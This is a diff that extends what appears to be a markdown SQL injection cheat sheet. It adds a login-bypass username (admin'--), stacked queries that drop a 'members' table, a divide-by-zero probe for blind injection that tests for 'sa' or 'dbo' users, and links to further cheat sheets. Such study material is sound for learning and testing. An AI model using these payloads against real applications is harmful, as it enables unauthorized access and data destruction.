@@ -48,6 +48,26 @@ SELECT * FROM Users WHERE UserId = 105; DROP TABLE Suppliers;
 ```
 __________________________________________________________________
 
+Commenting the rest of the query might be useful
+
+Username: admin'--
+__________________________________________________________________
+
+Both of them work by getting rid of stuff at the end of the query
+ID: 10; DROP TABLE members /* 
+ID:  10; DROP TABLE members --
+__________________________________________________________________
+
+If Statements are very important for  Blind SQL Injection:
+
+```
+if ((select user) = 'sa' OR (select user) = 'dbo') select 1 else select 1/0 (S) 
+```
+
+ps: This will divide by zero  if logged user is not "sa" or "dbo".
+
+_________________________________________________________________________
+
 
 # Resources
 
@@ -55,4 +75,5 @@ __________________________________________________________________
 * https://www.owasp.org/index.php/SQL_Injection
 * https://www.w3schools.com/sql/sql_injection.asp
 * https://www.acunetix.com/websitesecurity/sql-injection/
-
+* https://www.netsparker.com/blog/web-security/sql-injection-cheat-sheet/
+* http://pentestmonkey.net/cheat-sheet/sql-injection/mysql-sql-injection-cheat-sheet
